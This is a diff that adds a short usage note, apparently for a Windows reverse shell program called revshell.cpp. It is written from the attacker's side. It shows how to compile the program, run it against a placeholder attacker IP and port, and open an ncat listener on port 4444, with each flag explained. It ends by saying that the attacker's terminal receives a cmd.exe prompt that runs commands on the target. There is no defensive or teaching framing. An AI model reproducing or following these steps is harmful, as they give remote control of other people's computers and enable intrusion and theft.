@@ -1,0 +1,17 @@
+Open a Developer Command Prompt and run
+
+cl /EHsc revshell.cpp /link ws2_32.lib
+revshell.exe <attacker_IP> <port>
+
+On the attacker's machine run
+
+ncat -lvnp 4444
+-l : listen mode
+
+-v : verbose (shows connection details)
+
+-n : skip DNS resolution
+
+-p 4444 : port to listen on
+
+Once the target’s reverse shell executes, the attacker’s terminal will receive a Windows cmd.exe prompt. Commands typed are executed on the target.
